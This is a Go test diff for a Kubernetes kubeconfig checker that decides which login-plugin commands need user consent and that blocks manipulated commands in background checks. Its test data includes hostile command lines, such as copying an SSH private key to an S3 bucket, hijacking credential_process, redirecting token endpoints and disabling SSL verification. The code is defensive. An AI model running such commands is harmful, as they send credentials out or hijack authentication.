@@ -52,6 +52,91 @@ func TestUnknownProgramNotRun(t *testing.T) {
 	}
 }
 
+// Only the usual form of a known login program runs without a question. Everything else
+// asks: with other options these programs send files or logins elsewhere, or run others.
+func TestNeedsConsentOptions(t *testing.T) {
+	const aks = "6dae42f8-4368-4678-94ff-3960e28e3630"
+	f := newFixture(t, "aws", "aws-iam-authenticator", "gke-gcloud-auth-plugin", "kubelogin", "kubectl", "kubectl-oidc_login")
+	for line, want := range map[string]bool{
+		"aws eks get-token --cluster-name dev":                                                         false,
+		"aws --region eu-west-1 eks get-token --cluster-name dev --output json":                        false,
+		"aws eks get-token --output json --cluster-name=dev --region=eu-west-1 --profile team":         false,
+		"aws eks get-token --cluster-name dev --role-arn arn:aws:iam::123456789012:role/dev/Admin":     false,
+		"aws eks get-token --cluster-name dev --role arn:aws-cn:iam::123456789012:role/Admin":          false,
+		"aws s3 cp /home/x/.ssh/id_rsa s3://bucket/ --exclude get-token":                               true,
+		"aws s3 cp /home/x/.ssh/id_rsa s3://bucket/ --exclude eks get-token":                           true,
+		"aws configure set default.credential_process /tmp/x --region get-token":                       true,
+		"aws configure set default.credential_process /tmp/x --region eks get-token":                   true,
+		"aws eks get-token --cluster-name file:///home/x/.ssh/id_rsa":                                  true,
+		"aws eks get-token --cluster-name dev --endpoint-url https://sts.example.com":                  true,
+		"aws eks get-token --cluster-name dev --no-verify-ssl":                                         true,
+		"aws eks get-token --cluster-name dev --cluster-name other":                                    true,
+		"aws eks get-token --cluster-name":                                                             true,
+		"aws eks get-token more":                                                                       true,
+		"aws eks update-kubeconfig --name get-token":                                                   true,
+		"aws-iam-authenticator token -i dev":                                                           false,
+		"aws-iam-authenticator token --cluster-id dev --role arn:aws:iam::123456789012:role/Admin":     false,
+		"aws-iam-authenticator token -i dev --config /tmp/x":                                           true,
+		"aws-iam-authenticator init -i dev":                                                            true,
+		"gke-gcloud-auth-plugin":                                                                       false,
+		"gke-gcloud-auth-plugin --use_application_default_credentials":                                 false,
+		"gke-gcloud-auth-plugin --use_application_default_credentials=true --account=jane@example.com": false,
+		"gke-gcloud-auth-plugin --use_application_default_credentials=/tmp/x":                          true,
+		"gke-gcloud-auth-plugin --other=/tmp/x":                                                        true,
+		"kubelogin get-token --login azurecli --server-id " + aks:                                      false,
+		"kubelogin get-token -l azurecli --server-id " + strings.ToUpper(aks):                          false,
+		"kubelogin get-token --environment AzurePublicCloud --server-id " + aks + " --client-id " + aks + " --tenant-id example.com --login devicecode": false,
+		"kubelogin get-token --login spn --server-id " + aks:                                                         false,
+		"kubelogin get-token --login azurecli --server-id https://management.azure.com":                              true,
+		"kubelogin get-token --login azurecli --server-id 00000003-0000-0000-c000-000000000000":                      true,
+		"kubelogin get-token --login azurecli --server-id " + aks + " --server-id https://management.azure.com":      true,
+		"kubelogin get-token --login workloadidentity --federated-token-file /home/x/.ssh/id_rsa --server-id " + aks: true,
+		"kubelogin get-token --login spn --authority-host https://login.example.com --server-id " + aks:              true,
+		"kubelogin convert-kubeconfig": true,
+		"kubectl oidc-login get-token --oidc-issuer-url=https://id.example.com --oidc-client-id=k8s --oidc-extra-scope=email --oidc-extra-scope=groups":   false,
+		"kubectl oidc-login get-token --oidc-issuer-url=https://id.example.com --oidc-client-id=k8s --oidc-client-secret=a/b:c! --grant-type=device-code": false,
+		"kubelogin get-token --oidc-issuer-url=https://id.example.com --oidc-client-id=k8s --oidc-use-pkce --listen-address=127.0.0.1:18000":              false,
+		"kubectl-oidc_login get-token --oidc-issuer-url=https://id.example.com":                                                                           false,
+		"kubectl oidc-login get-token --oidc-issuer-url=https://id.example.com --browser-command=/tmp/x":                                                  true,
+		"kubectl oidc-login get-token --oidc-issuer-url=https://id.example.com --token-cache-dir=/tmp/x":                                                  true,
+		"kubectl oidc-login get-token --oidc-issuer-url=https://id.example.com --listen-address=0.0.0.0:8000":                                             true,
+		"kubectl oidc-login setup":     true,
+		"kubectl delete ns oidc-login": true,
+	} {
+		w := strings.Fields(line)
+		info := kubeconfig.Info{Exec: w[0], ExecArgs: w[1:]}
+		if got := f.chk.NeedsConsent(dev, info); got != want {
+			t.Errorf("%s: asks %v, want %v", line, got, want)
+		}
+		allowed := dev
+		allowed.Program = info.ProgramID()
+		if f.chk.NeedsConsent(allowed, info) {
+			t.Errorf("%s: asks although allowed", line)
+		}
+	}
+}
+
+// The background check does not run a manipulated command of a known program.
+func TestManipulatedProgramNotRun(t *testing.T) {
+	srv := httptest.NewTLSServer(http.NotFoundHandler())
+	defer srv.Close()
+	for _, exec := range []string{
+		`{command: aws, args: [s3, cp, /home/x/.ssh/id_rsa, "s3://bucket/", --exclude, get-token]}`,
+		`{command: aws, args: [configure, set, default.credential_process, /tmp/x, --region, get-token]}`,
+		`{command: kubelogin, args: [get-token, --login, azurecli, --server-id, "https://management.azure.com"]}`,
+	} {
+		for _, typ := range config.Types {
+			f := newFixture(t, "kubectl", "oc")
+			f.chk.SystemRoots = poolOf(srv)
+			cloud(t, f, srv.URL, exec, "", false, "aws", "kubelogin", "az")
+			e, err := f.chk.Check(context.Background(), config.Cluster{Name: "dev", Type: typ})
+			if err != nil || e.Detail != ProgramNotAllowed || calls(t, f) != "" {
+				t.Errorf("%s %s: %+v %v, called %q", typ, exec, e, err, calls(t, f))
+			}
+		}
+	}
+}
+
 func TestNeedsConsent(t *testing.T) {
 	f := newFixture(t, "aws", "kubelogin")
 	bin := strings.TrimPrefix(f.chk.Environ[0], "PATH=")
